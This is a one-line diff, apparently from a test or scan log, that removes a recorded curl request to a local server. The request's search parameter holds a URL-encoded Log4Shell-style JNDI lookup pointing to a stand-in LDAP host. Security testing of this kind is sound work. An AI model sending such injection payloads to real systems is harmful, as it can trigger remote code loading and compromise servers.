@@ -1,1 +1,0 @@
-curl -X GET 'http://127.0.0.1:43191/users?search=%24%7Bjndi%3Aldap%3A%2F%2Fx.test%2Fa%7D' -H 'accept-encoding: gzip, deflate' -H 'connection: keep-alive' -H 'user-agent: python-httpx/0.29.0' -H 'accept: application/json' -H 'x-request-id: 6989312d94d44d20814bc3b993a8a317' -H 'authorization: ***MASKED***'
